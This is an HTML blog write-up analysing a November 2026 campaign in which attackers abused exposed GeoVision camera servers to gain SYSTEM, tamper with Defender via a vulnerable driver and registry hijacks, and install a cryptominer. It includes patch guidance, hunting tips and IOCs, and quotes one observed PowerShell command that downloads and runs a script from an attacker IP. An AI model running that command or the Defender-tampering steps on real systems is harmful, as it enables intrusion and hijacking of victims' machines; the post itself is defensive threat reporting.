@@ -1,0 +1,127 @@
+<!DOCTYPE html>
+<html lang="en"><head><meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta name="theme-color" content="#0B0C0E">
+<title>CVE-2026-42369: GeoVision Camera Servers Mined Crypto at 13 Organizations — Aditya Sunny</title>
+<meta name="description" content="Huntress (13 Nov 2026): attackers used internet-exposed GeoVision GV-VMS WebCam Server flaws — most likely CVE-2026-42369 (10.0), CVE-2026-7372 or CVE-2026-42370 (9.0) — to get SYSTEM, blind Defender with a vulnerable driver, and install XMRig at 13 organizations. The flaws were patched in April 2026; victims ran a 2024 build.">
+<link rel="canonical" href="https://adityasunny06.cv/writeups/geovision-cryptomining">
+<meta property="og:type" content="article"><meta property="og:title" content="CVE-2026-42369: GeoVision Camera Servers Mined Crypto at 13 Organizations">
+<meta property="og:description" content="Huntress (13 Nov 2026): attackers used internet-exposed GeoVision GV-VMS WebCam Server flaws — most likely CVE-2026-42369 (10.0), CVE-2026-7372 or CVE-2026-42370 (9.0) — to get SYSTEM, blind Defender with a vulnerable driver, and install XMRig at 13 organizations. The flaws were patched in April 2026; victims ran a 2024 build.">
+<meta property="og:image" content="https://adityasunny06.cv/img/geovision-cryptomining.jpg">
+<meta name="twitter:card" content="summary_large_image">
+<meta name="google-site-verification" content="RTqb5ChXSLkseQvgH2pC3Ld8kGVqDATebiURzQiFjfo"><script async src="https://www.googletagmanager.com/gtag/js?id=G-4DJWPVEJFZ"></script><script>window.dataLayer=window.dataLayer||[];function gtag(){dataLayer.push(arguments)}gtag("js",new Date());gtag("config","G-4DJWPVEJFZ");</script>
+<link rel="icon" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'><text y='.9em' font-size='90'>🛡️</text></svg>">
+<link rel="preconnect" href="https://fonts.googleapis.com"><link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Space+Grotesk:wght@500;700&family=Instrument+Serif:ital@0;1&family=Inter:wght@400;500;600&family=JetBrains+Mono:wght@400;600&display=swap" rel="stylesheet">
+<script type="application/ld+json">{"@context": "https://schema.org", "@type": "BlogPosting", "headline": "CVE-2026-42369: GeoVision Camera Servers Mined Crypto at 13 Organizations", "description": "Huntress (13 Nov 2026): attackers used internet-exposed GeoVision GV-VMS WebCam Server flaws \u2014 most likely CVE-2026-42369 (10.0), CVE-2026-7372 or CVE-2026-42370 (9.0) \u2014 to get SYSTEM, blind Defender with a vulnerable driver, and install XMRig at 13 organizations. The flaws were patched in April 2026; victims ran a 2024 build.", "image": "https://adityasunny06.cv/img/geovision-cryptomining.jpg", "author": {"@type": "Person", "name": "Aditay Kumar"}, "datePublished": "2026-12-06", "mainEntityOfPage": "https://adityasunny06.cv/writeups/geovision-cryptomining"}</script><script type="application/ld+json">{"@context": "https://schema.org", "@type": "FAQPage", "mainEntity": [{"@type": "Question", "name": "Which CVE did the attackers actually use?", "acceptedAnswer": {"@type": "Answer", "text": "Unknown. Huntress did not determine which of the three flaws (CVE-2026-7372, CVE-2026-42369, CVE-2026-42370) was exploited; exploitation of a known WebCam Server flaw is the most likely explanation. All three are fixed by the same updates."}}, {"@type": "Question", "name": "Was this a zero-day?", "acceptedAnswer": {"@type": "Answer", "text": "No \u2014 most likely not. The candidate flaws were disclosed and patched in April 2026; victims were running an old 2024 build (17.4.8.0) that predates the fixes."}}, {"@type": "Question", "name": "Is XMRig itself malware?", "acceptedAnswer": {"@type": "Answer", "text": "No. XMRig is a legitimate open-source Monero miner; here attackers installed it without permission to steal compute. The miner is the symptom \u2014 the SYSTEM-level foothold is the real problem."}}, {"@type": "Question", "name": "I run GeoVision at home or in a small business \u2014 am I affected?", "acceptedAnswer": {"@type": "Answer", "text": "Only if your GV-VMS WebCam Server is reachable from the internet and unpatched. Update to the fixed build and take it off the public internet (VPN / IP allowlist)."}}]}</script>
+<style>:root{--bg:#0B0C0E;--raise:#131518;--raise2:#1A1D21;--line:#23262B;--ink:#F2F3F5;--body:#B7BBC2;--muted:#7A7F88;--acc:#D8FF3E;--crit:#FF4D5E;--high:#FF8A3D;--med:#FFC531;--low:#4CC2FF}
+*{box-sizing:border-box}html{scroll-behavior:smooth}
+body{margin:0;background:var(--bg);color:var(--body);font:16px/1.75 "Inter",system-ui,sans-serif;-webkit-font-smoothing:antialiased}
+::selection{background:var(--acc);color:#0B0C0E}
+a{color:var(--acc);text-decoration:none}a:hover{text-decoration:underline}
+.wrap{max-width:780px;margin:0 auto;padding:0 20px}
+.top{position:sticky;top:0;z-index:50;background:rgba(11,12,14,.82);backdrop-filter:blur(14px);border-bottom:1px solid var(--line)}
+.topin{max-width:1180px;margin:0 auto;padding:14px 20px;display:flex;justify-content:space-between;align-items:center}
+.logo{font-family:"Space Grotesk";font-weight:700;color:var(--ink);font-size:1.15rem}.logo em{font-family:"Instrument Serif";font-style:italic;color:var(--acc);font-weight:400}
+.top nav a{color:var(--body);margin-left:18px;font-size:.92rem}.top nav a:hover{color:var(--acc);text-decoration:none}
+.kick{font-family:"JetBrains Mono",monospace;font-size:.78rem;letter-spacing:.14em;text-transform:uppercase;color:var(--acc);margin:44px 0 10px}
+h1{font-family:"Space Grotesk";font-size:clamp(1.9rem,5.4vw,3rem);line-height:1.12;color:var(--ink);margin:0 0 14px}
+h1 em{font-family:"Instrument Serif";font-style:italic;color:var(--acc);font-weight:400}
+h2{font-family:"Space Grotesk";color:var(--ink);font-size:1.45rem;margin:38px 0 10px}
+h3{font-family:"Space Grotesk";color:var(--ink);font-size:1.12rem;margin:26px 0 8px}
+p{margin:0 0 16px}ul,ol{margin:0 0 16px;padding-left:22px}li{margin:6px 0}
+code{font-family:"JetBrains Mono",monospace;font-size:.86em;background:var(--raise2);padding:2px 6px;border-radius:6px;color:var(--ink)}
+pre{background:var(--raise);border:1px solid var(--line);border-radius:12px;padding:16px;overflow-x:auto;font-family:"JetBrains Mono",monospace;font-size:.85rem;line-height:1.6;color:var(--body)}
+.hero{width:100%;border-radius:18px;border:1px solid var(--line);margin:22px 0 6px;aspect-ratio:16/9;object-fit:cover}
+.cap{font-size:.82rem;color:var(--muted);margin-bottom:20px}
+.meta{display:flex;flex-wrap:wrap;gap:8px;margin:16px 0 6px}
+.pill{font-family:"JetBrains Mono",monospace;font-size:.72rem;letter-spacing:.06em;padding:5px 11px;border-radius:999px;border:1px solid var(--line);background:var(--raise);color:var(--body)}
+.sev-Critical{color:var(--crit);border-color:var(--crit)}.sev-High{color:var(--high);border-color:var(--high)}.sev-Medium{color:var(--med);border-color:var(--med)}.sev-Multiple{color:var(--acc);border-color:var(--acc)}
+.tldr{background:var(--raise);border:1px solid var(--line);border-left:4px solid var(--acc);border-radius:12px;padding:18px 20px;margin:22px 0}
+.tldr b{color:var(--ink)}
+table{width:100%;border-collapse:collapse;margin:14px 0 20px;font-size:.94rem}
+td,th{border:1px solid var(--line);padding:9px 12px;text-align:left}th{color:var(--ink);background:var(--raise)}
+.cta{background:var(--raise);border:1px solid var(--line);border-radius:16px;padding:24px;margin:40px 0}
+.cta h3{margin-top:0}
+footer{border-top:1px solid var(--line);margin-top:56px;padding:26px 0 44px;color:var(--muted);font-size:.9rem}
+.grid{max-width:1180px;margin:0 auto;padding:0 20px;display:grid;grid-template-columns:1fr;gap:18px}
+@media(min-width:760px){.grid{grid-template-columns:1fr 1fr}}
+@media(min-width:1080px){.grid{grid-template-columns:repeat(3,1fr)}}
+.post{background:var(--raise);border:1px solid var(--line);border-radius:18px;overflow:hidden;display:flex;flex-direction:column;transition:transform .25s,border-color .25s}
+.post:hover{transform:translateY(-4px);border-color:var(--acc)}
+.post img{width:100%;aspect-ratio:16/9;object-fit:cover;display:block}
+.post .pb{padding:18px 20px 20px;display:flex;flex-direction:column;gap:8px;flex:1}
+.post h3{margin:0;font-size:1.12rem;line-height:1.35}
+.post h3 a{color:var(--ink)}.post h3 a:hover{color:var(--acc);text-decoration:none}
+.post p{font-size:.92rem;margin:0;flex:1}
+.post .pm{font-family:"JetBrains Mono",monospace;font-size:.74rem;color:var(--muted);letter-spacing:.05em}
+.pagehead{max-width:1180px;margin:0 auto;padding:48px 20px 26px}
+.pagehead h1{font-size:clamp(2.4rem,7vw,4.4rem);margin:0}
+</style></head>
+<body>
+<header class="top"><div class="topin"><a class="logo" href="/">Aditya <em>Sunny</em></a>
+<nav><a href="/">Home</a><a href="/#findings">Findings</a><a href="/blog">Blog</a><a href="/tools">Tools</a><a href="mailto:sr558079@gmail.com">Contact</a></nav></div></header>
+<main class="wrap">
+<p class="kick">Trending · CVE-2026-42369 · Researched Deep-Dive</p>
+<h1>The camera server <em>was the way in</em></h1>
+<div class="meta"><span class="pill">Topic: Trending today</span><span class="pill">CVE: CVE-2026-42369 (likely)</span><span class="pill">CVSS: 10.0 Critical</span><span class="pill">Status: Exploited in the wild · Fix available</span></div>
+<img class="hero" src="/img/geovision-cryptomining.jpg" alt="A dark camera dome with glowing lime coin rings circling it" loading="eager">
+<p class="cap">A patched flaw from April, an unpatched 2024 build in November — and a miner running as SYSTEM.</p>
+<div class="tldr"><b>TL;DR —</b> <b>Huntress</b> (13 November 2026) found attackers abusing internet-exposed <b>GeoVision GV-VMS</b> camera servers to deploy the <b>XMRig</b> cryptominer at <b>13 organizations</b>, mostly on <b>8–10 November</b>. The entry point was most likely one of three unauthenticated remote-code flaws in the WebCam Server disclosed in April 2026 — <b>CVE-2026-42369 (10.0)</b>, <b>CVE-2026-7372 (9.0)</b> or <b>CVE-2026-42370 (9.0)</b> — but Huntress did not determine which one. The chain is the textbook: RCE as <b>SYSTEM</b>, Defender blinded with a vulnerable kernel driver and registry hijacks, a Go loader with a decentralised command channel, scheduled-task persistence, and a miner. The flaws were patched in April; the sampled victims ran <b>GV-VMS 17.4.8.0, a build compiled in April 2024</b>. This is a patching failure, not a zero-day.</div>
+<h2>Why this leads the day</h2>
+<p>A camera server in a back closet is a Windows box on the corporate network — and defenders forget it exists. GeoVision's WebCam Server is the remote-viewing feature of a video management system, and when it is exposed to the internet it is an unauthenticated RCE away from SYSTEM. The incident is also a perfect illustration of the 2026 reality: the dangerous bugs are often the ones already patched, sitting on systems nobody updated. The miner is almost the least of it — the same foothold drops ransomware tomorrow, and the loader can fetch other payloads. (For another industrial-control flaw with the same 'patch it now' shape, see <a href="/writeups/codesys-cve-2026-127148">CODESYS CVE-2026-127148</a> — and for a firewall bypass of the same vintage, <a href="/writeups/linux-netfilter-cve-2026-139281">Linux netfilter CVE-2026-139281</a>.)</p>
+<h2>The mechanism: RCE to miner in five moves</h2>
+<ul>
+<li><b>Step 1 — entry.</b> Attackers found internet-exposed GV-VMS WebCam Server interfaces (Shodan searches of victims' external IPs showed exposed GeoVision devices). Most likely they exploited one of the three known unauthenticated RCE flaws — exact CVE unconfirmed.</li>
+<li><b>Step 2 — SYSTEM shell.</b> The GeoVision service <code>GeoStartupAgentService.exe</code> spawned <code>cmd.exe</code>, which ran PowerShell — on many endpoints under the <code>NT AUTHORITY\SYSTEM</code> account, the highest Windows privilege. Command observed: <code>powershell -c iex (new-object net.webclient).downloadstring('http://45.32.117.34/a')</code>.</li>
+<li><b>Step 3 — script chain.</b> Three PowerShell scripts (<code>a</code>, <code>b</code>, <code>c</code>) from <code>45.32.117.34</code>. Script <code>a</code> ran in memory, probed for writable folders and checked if Defender was active. Script <code>b</code> was written to disk, launched via WMI, and downloaded a vulnerable kernel driver. Script <code>c</code> ran in memory and fetched the loader.</li>
+<li><b>Step 4 — Defender tampering (BYOVD).</b> Script <code>b</code> downloaded <code>kvckiller.sys</code> — identified as <code>wsftprm.sys</code>, a Windows kernel-mode driver previously abused in Bring-Your-Own-Vulnerable-Driver attacks to tamper with antivirus. The attackers also set three <b>IFEO (Image File Execution Options) Debugger hijacks</b> in the Registry, redirecting launches of <code>MsMpEng.exe</code> (Defender engine), <code>SecurityHealthService.exe</code> and <code>SecurityHealthSystray.exe</code> to <code>systray.exe</code>, so the security components would not start. Huntress notes this is an <i>attempt</i> to interfere with launch, not proof Defender was disabled on every host.</li>
+<li><b>Step 5 — loader, persistence, payload.</b> Script <code>c</code> downloaded <code>update.exe</code>, a custom <b>Golang loader</b> reaching out to <code>156.246.94.183</code> (domain <code>cctv-update.top</code>, registered 7 Nov 2026 — one day before the main burst). The loader contains a <b>BitTorrent Mainline DHT client + PKARR resolver</b>, so the operator can publish new server addresses under a public key and move infrastructure without a domain. On some hosts it created scheduled tasks <code>PackageUpdater</code> (re-runs <code>update.exe</code> every 15 minutes) and <code>PackageUpdater_Startup</code> (runs at boot as SYSTEM). The loader downloaded <b>XMRig</b> as <code>ApplyUpdate.exe</code> and mined Monero on the victims' CPUs. Huntress saw no evidence of access being sold or used for another purpose in these incidents.</li>
+</ul>
+<h2>Versions: affected and fixed</h2>
+<table>
+<tr><th>Item</th><th>Detail</th></tr>
+<tr><td>Candidate CVEs</td><td><b>CVE-2026-42369 — 10.0</b> (CWE-787, stack overflow in the gvapi endpoint, unbounded copy of a base64-decoded Authorization header into a 256-byte stack buffer, binary compiled without ASLR); <b>CVE-2026-7372 — 9.0</b> and <b>CVE-2026-42370 — 9.0</b> (WebCam Server Login stack overflows). All unauthenticated RCE. Entry CVE unconfirmed.</td></tr>
+<tr><td>Affected</td><td><b>GeoVision GV-VMS with WebCam Server enabled and exposed to the internet.</b> Per GeoVision's November notice: V20.0.2 and earlier, V18.3.5, V17.4.8. Sampled victims ran 17.4.8.0 (April 2024 build).</td></tr>
+<tr><td>Fixed</td><td><b>V20.1.3 / V18.3.5.25 / V17.4.8.65</b> (November advisory GV-SFW-2026-11-01). April advisory GV-VMS-2026-04-01 also names V21.0.0+ and branch builds V20.0.2.10 / V18.3.5.22 / V17.4.8.58 — use the November advisory's numbers as current.</td></tr>
+<tr><td>KEV / exploitation</td><td><b>None of the three is in CISA KEV.</b> Actively exploited in the wild — Huntress SOC observed malicious activity at 13 organizations, 8–10 Nov 2026. No public PoC confirmed as of the May 2026 write-ups; current PoC status not verified.</td></tr>
+<tr><td>Disclosure</td><td>GeoVision advisory GV-VMS-2026-04-01 (27 Apr 2026); CVEs published to NVD 4 May 2026. November advisory GV-SFW-2026-11-01 (11 Nov 2026).</td></tr>
+</table>
+<h2>Scoring — the honest disagreements</h2>
+<ul>
+<li><b>The entry CVE is unconfirmed.</b> Huntress explicitly did not determine which vulnerability was used. This post names the three candidates and their scores; it does not claim one of them was the entry point.</li>
+<li><b>Disclosure date: 11 or 12 November?</b> Some sources date GeoVision's warning to 11 November, others to 12 November. Treat 11 November as the advisory date and 12 November as when some outlets reported it.</li>
+<li><b>Account count differs inside Huntress's own advisory</b> — 'ten accounts' in the background, 'nine accounts' in the MITRE table. The 13-organization figure is consistent everywhere; use that.</li>
+<li><b>Fixed-build numbers differ between the April and November advisories.</b> This post uses the November advisory's builds (V20.1.3 / V18.3.5.25 / V17.4.8.65) as the current recommendation.</li>
+</ul>
+<h2>Exploitation timeline</h2>
+<table>
+<tr><th>Date</th><th>Event</th></tr>
+<tr><td>24 Apr 2024</td><td>GV-VMS 17.4.8.0 build compiled — the version later found on victim hosts.</td></tr>
+<tr><td>27 Apr 2026</td><td><b>GeoVision advisory GV-VMS-2026-04-01</b> publishes CVE-2026-7372, CVE-2026-42369, CVE-2026-42370.</td></tr>
+<tr><td>4 May 2026</td><td>The three CVEs published to NVD.</td></tr>
+<tr><td>7 Nov 2026</td><td>Attacker domain <b>cctv-update.top</b> registered (02:40 UTC) — one day before the main burst.</td></tr>
+<tr><td>8–10 Nov 2026</td><td><b>Bulk of the attacks; malicious activity at 13 organizations.</b></td></tr>
+<tr><td>11 Nov 2026</td><td>GeoVision discloses the attacks / publishes advisory GV-SFW-2026-11-01.</td></tr>
+<tr><td>13 Nov 2026</td><td><b>Huntress publishes its threat advisory</b> (14:00 UTC).</td></tr>
+<tr><td>5 Dec 2026</td><td>Incident resurfaces in the daily CVE threat briefs — why it is trending now.</td></tr>
+</table>
+<h2>If you run GeoVision: get it off the internet, then patch</h2>
+<ol>
+<li><b>Take GV-VMS / WebCam Server off the public internet;</b> put remote viewing behind a VPN or restrict it to trusted IPs.</li>
+<li><b>Update to V20.1.3, V18.3.5.25, or V17.4.8.65</b> (per branch). GeoVision also published a Malware Removal Guide in its November advisory.</li>
+<li><b>Hunt for compromise:</b> <code>cmd.exe</code>/PowerShell spawned by <code>GeoStartupAgentService.exe</code>; scheduled tasks <code>PackageUpdater</code> / <code>PackageUpdater_Startup</code>; IFEO Debugger registry keys for <code>MsMpEng.exe</code>, <code>SecurityHealthService.exe</code>, <code>SecurityHealthSystray.exe</code>; files <code>update.exe</code>, <code>ApplyUpdate.exe</code>, <code>kvckiller.sys</code>/<code>wsftprm.sys</code>; DNS queries to 8.8.8.8/8.8.4.4/1.1.1.1 from non-system processes; outbound UDP DHT traffic on port 6881 from <code>WebCamServer.exe</code>.</li>
+<li><b>Key IOCs (Huntress):</b> IPs 45.32.117.34, 156.246.94.183, 2.59.133.151; domain <code>cctv-update.top</code>.</li>
+<li><b>If compromise is found: isolate hosts and preserve evidence before cleaning.</b></li>
+</ol>
+<h2>The hunter's takeaway</h2>
+<p>Four lessons. First: <b>a 'boring' camera server is a Windows box on the corporate network.</b> Internet-facing management software is part of the attack surface, and defenders often forget it — which is exactly why attackers look there. Second: <b>the likely entry point was a known, patched flaw.</b> Patching matters more than zero-days; the April fix existed for seven months before the November attacks. Third: <b>learn the chain, not just the CVE</b> — unauthenticated RCE, then SYSTEM, then defence evasion (BYOVD driver + IFEO hijack), then persistence (scheduled tasks), then payload (miner). A miner today means the same foothold could drop ransomware tomorrow. Fourth: <b>study the loader's DHT/PKARR design.</b> No fixed domain to block, no single server to seize — the operator publishes new addresses under a public key. Modern resilience is a thing worth understanding, because blocking one domain no longer ends the campaign.</p>
+<h2>Beginner Breakdown</h2>
+<p><b>The vuln class, in simple words:</b> <i>stack-based buffer overflow (CWE-787)</i> — the program copies data into a fixed-size space in memory without checking the size, and the extra data spills over and overwrites what comes next. Here the attacker controlled the size by sending a long, base64-encoded Authorization header; the overflow let them run their own code. And because the service ran as SYSTEM, their code ran with the highest Windows privilege.</p>
+<p><b>How a hunter finds the signal:</b> you do not need the camera. Internet-facing management interfaces are discoverable with Shodan-style searches — read-only exposure data is the recon. The finding itself is the version: a 2024 build of software with April 2026 RCE fixes is a finding you can state from the banner alone.</p>
+<p><b>Where to practice legally:</b> only test systems you own or have written permission for. Lab it with a local GV-VMS install, or practice the same overflow class on intentionally vulnerable images (OWASP IoTGoat, Damn Vulnerable IoT). Never probe someone else's camera server.</p>
+<p style="color:var(--muted);font-size:.88rem">Sources (researched 6 Dec 2026): Huntress, 'GeoVision Camera Software Abused to Deploy XMRig Cryptominer' (primary research, 13 Nov 2026 — 13 organizations, 8–10 Nov, SYSTEM shell, BYOVD driver, IFEO hijacks, DHT/PKARR loader, IOCs); Help Net Security (16 Nov 2026 — version details); GeoVision advisory GV-VMS-2026-04-01 (27 Apr 2026) and GV-SFW-2026-11-01 (11 Nov 2026); OpenCVE (CVE-2026-42369 10.0, CVE-2026-7372 9.0, CVE-2026-42370 9.0, none in KEV); Carthage Electronics 5 Dec 2026 CVE threat brief (why it trended). Where sources disagreed, this post says so: entry CVE unconfirmed; disclosure 11 vs 12 Nov; account count 10 vs 9 inside Huntress's advisory; fixed builds differ between April and November advisories.</p>
+<div class="cta"><h3>Found something similar?</h3><p>I help teams verify and fix issues like this — and I retest my own reports for free. Reach me at <a href="mailto:sr558079@gmail.com">sr558079@gmail.com</a> or read more <a href="/blog">writeups</a>.</p></div>
+</main>
+<footer><div class="wrap">© 2026 Aditay Kumar (Aditya Sunny) · Arwal, Bihar, India · <a href="/blog">All writeups</a> · <a href="/">adityasunny06.cv</a></div></footer>
+</body></html>
